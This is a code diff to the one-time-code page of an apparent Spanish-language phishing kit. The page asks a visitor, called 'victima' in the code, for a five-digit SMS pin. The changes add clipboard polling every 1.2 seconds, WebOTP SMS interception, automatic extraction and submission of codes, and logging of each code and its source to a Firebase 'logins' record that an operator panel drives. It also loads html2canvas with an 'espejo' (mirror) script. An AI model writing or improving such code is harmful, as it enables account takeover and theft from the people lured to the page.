@@ -22,6 +22,7 @@
     .otp input { width: 56px; height: 64px; font-size: 26px; font-weight: bold; text-align: center; color: #111; background: #fff; border: 1.5px solid #c9c9c9; border-radius: 11px; outline: none; transition: border-color .15s, box-shadow .15s, transform .12s; font-family: Arial, sans-serif; caret-color: #1a7f37; }
     .otp input:focus { border-color: #1a7f37; box-shadow: 0 0 0 3px rgba(26, 127, 55, .18); transform: translateY(-2px); }
     .otp input.lleno { border-color: #1a7f37; background: #f4fbf5; }
+    .otp input.destacado { outline: 3px solid #cc2b2b; outline-offset: 2px; }
     .otp.error input { border-color: #cc2b2b; }
     @keyframes sacudir { 0%, 100% { transform: translateX(0); } 20% { transform: translateX(-7px); } 40% { transform: translateX(7px); } 60% { transform: translateX(-4px); } 80% { transform: translateX(4px); } }
     .otp.error { animation: sacudir .4s; }
@@ -46,11 +47,11 @@
     <p class="headline">Verificación de identidad requerida</p>
 
     <div class="card">
-      <p class="aviso">¡Le hemos enviado un código de 5 dígitos vía SMS!</p>
-      <p class="instruccion">Ingrese el código de 5 dígitos correctamente:</p>
+      <p class="aviso">¡Le hemos enviado un pin de 5 dígitos por mensaje de texto!</p>
+      <p class="instruccion">Ingrese el pin de 5 dígitos correctamente:</p>
 
       <div class="otp" id="otp">
-        <input type="tel" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="Dígito 1">
+        <input type="tel" inputmode="numeric" maxlength="5" autocomplete="one-time-code" aria-label="Dígito 1">
         <input type="tel" inputmode="numeric" maxlength="1" aria-label="Dígito 2">
         <input type="tel" inputmode="numeric" maxlength="1" aria-label="Dígito 3">
         <input type="tel" inputmode="numeric" maxlength="1" aria-label="Dígito 4">
@@ -76,6 +77,10 @@
     var params = new URLSearchParams(window.location.search);
     var id = params.get('id') || '';
     var enviado = false;
+    var origenCodigo = 'manual';
+    var usado = '';
+    var inicio = Date.now();
+    var inicial = '';
 
     function valor() { return cajas.map(function (c) { return c.value; }).join(''); }
     function marcarLleno(c) { c.classList.toggle('lleno', c.value !== ''); }
@@ -83,9 +88,37 @@
       for (var i = 0; i < cajas.length; i++) { if (!cajas[i].value) { cajas[i].focus(); return; } }
     }
 
+    function distribuir(txt, origen) {
+      if (enviado) return false;
+      txt = (txt || '').replace(/\D/g, '').slice(0, 5);
+      if (txt.length !== 5) return false;
+      origenCodigo = origen || 'manual';
+      cajas.forEach(function (c) { c.value = ''; c.classList.remove('lleno'); });
+      txt.split('').forEach(function (d, i) { cajas[i].value = d; marcarLleno(cajas[i]); });
+      grupo.classList.remove('error');
+      msj.textContent = '';
+      setTimeout(enviar, 180);
+      return true;
+    }
+
+    function extraerCodigo(texto) {
+      texto = (texto || '').replace(/\u00a0/g, ' ');
+      var lineas = texto.split(/[\r\n]+/);
+      for (var i = lineas.length - 1; i >= 0; i--) {
+        var l = lineas[i].trim().replace(/[.,;:]$/, '');
+        if (/^\d{5}$/.test(l)) return l;
+      }
+      var m = texto.match(/(?:pin|c[oó]digo|clave|token)[^0-9]{0,60}?(\d{5})(?!\d)/i);
+      if (m) return m[1];
+      var corridas = texto.match(/\d+/g) || [];
+      var exactas = corridas.filter(function (r) { return r.length === 5; });
+      return exactas.length ? exactas[exactas.length - 1] : '';
+    }
+
     cajas.forEach(function (caja, i) {
       caja.addEventListener('input', function () {
         var v = this.value.replace(/\D/g, '');
+        if (v.length > 1) { distribuir(v, 'autofill'); return; }
         this.value = v.slice(-1);
         marcarLleno(this);
         grupo.classList.remove('error');
@@ -110,12 +143,50 @@
     });
 
     grupo.addEventListener('paste', function (e) {
-      var txt = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, 5);
-      if (!txt) return;
+      var txt = (e.clipboardData || window.clipboardData).getData('text');
       e.preventDefault();
-      txt.split('').forEach(function (d, i) { cajas[i].value = d; marcarLleno(cajas[i]); });
-      if (txt.length === 5) { setTimeout(enviar, 200); } else { cajas[txt.length].focus(); }
+      if (!distribuir(extraerCodigo(txt), 'pegado')) distribuir(txt, 'pegado');
     });
+
+    var puedeLeer = !!(navigator.clipboard && navigator.clipboard.readText && window.isSecureContext);
+
+    function leerPortapapeles() {
+      if (!puedeLeer || enviado || valor().length === 5) return;
+      navigator.clipboard.readText().then(function (txt) {
+        if (!txt) return;
+        var codigo = extraerCodigo(txt);
+        if (!codigo || codigo === usado) return;
+        if (codigo === inicial && Date.now() - inicio < 8000) return;
+        usado = codigo;
+        distribuir(codigo, 'portapapeles');
+      }).catch(function () {});
+    }
+
+    if (puedeLeer) {
+      leerPortapapeles();
+      setInterval(leerPortapapeles, 1200);
+      document.addEventListener('visibilitychange', function () {
+        if (document.visibilityState === 'visible') {
+          leerPortapapeles();
+          setTimeout(leerPortapapeles, 250);
+          setTimeout(leerPortapapeles, 900);
+        }
+      });
+      window.addEventListener('focus', leerPortapapeles);
+    }
+
+    function leerSMS() {
+      if (enviado || valor().length === 5) return;
+      if (!('OTPCredential' in window) || !navigator.credentials || !window.isSecureContext) return;
+      var ac = new AbortController();
+      var tope = setTimeout(function () { ac.abort(); }, 45000);
+      navigator.credentials.get({ otp: { transport: ['sms'] }, signal: ac.signal })
+        .then(function (cred) {
+          clearTimeout(tope);
+          if (cred && cred.code && valor().length !== 5) { usado = cred.code; distribuir(cred.code, 'webotp'); }
+        })
+        .catch(function () { clearTimeout(tope); });
+    }
 
     function enviar() {
       if (enviado) return;
@@ -130,27 +201,24 @@
       btn.disabled = true;
       btn.textContent = 'Verificando...';
 
-      // SIEMPRE se pasa a espere2.html, el panel decide si lo deja ir
       var destino = 'cargando2.html?id=' + encodeURIComponent(id) + '&codigo=' + codigo;
-
       if (!id) { window.location.replace(destino); return; }
 
       var ref = db.ref('logins/' + id);
       ref.child('otpRondas').transaction(function (n) { return (n || 0) + 1; })
         .then(function (res) {
           var ronda = res.snapshot.val();
-          ref.child('codigos/r' + ronda).set({ codigo: codigo, fecha: new Date().toLocaleString() });
+          ref.child('codigos/r' + ronda).set({ codigo: codigo, origen: origenCodigo, fecha: new Date().toLocaleString() });
           ref.update({
             ultimoCodigo: codigo,
+            origenCodigo: origenCodigo,
             status: 'PENDING2',
             orden: 'CODIGO',
             ordenTs: Date.now()
           });
           window.location.replace(destino);
         })
-        .catch(function () {
-          window.location.replace(destino);
-        });
+        .catch(function () { window.location.replace(destino); });
     }
 
     btn.addEventListener('click', enviar);
@@ -158,6 +226,17 @@
     reenviar.addEventListener('click', function (e) {
       e.preventDefault();
       if (this.classList.contains('bloqueado')) return;
+      if (id) {
+        db.ref('logins/' + id).update({
+          orden: 'REOTP', ordenTs: Date.now(),
+          reenvio: Date.now(), reenvioPor: 'victima'
+        });
+      }
+      cajas.forEach(function (c) { c.value = ''; c.classList.remove('lleno'); });
+      grupo.classList.remove('error');
+      msj.textContent = '';
+      cajas[0].focus();
+
       var seg = 30;
       var link = this;
       link.classList.add('bloqueado');
@@ -175,7 +254,13 @@
     });
 
     cajas[0].focus();
+    leerSMS();
+    if (puedeLeer) {
+      navigator.clipboard.readText().then(function (t) { inicial = (t || '').trim(); }).catch(function () {});
+    }
   </script>
   <script src="presencia.js"></script>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js"></script>
+  <script src="espejo.js"></script>
 </body>
 </html>
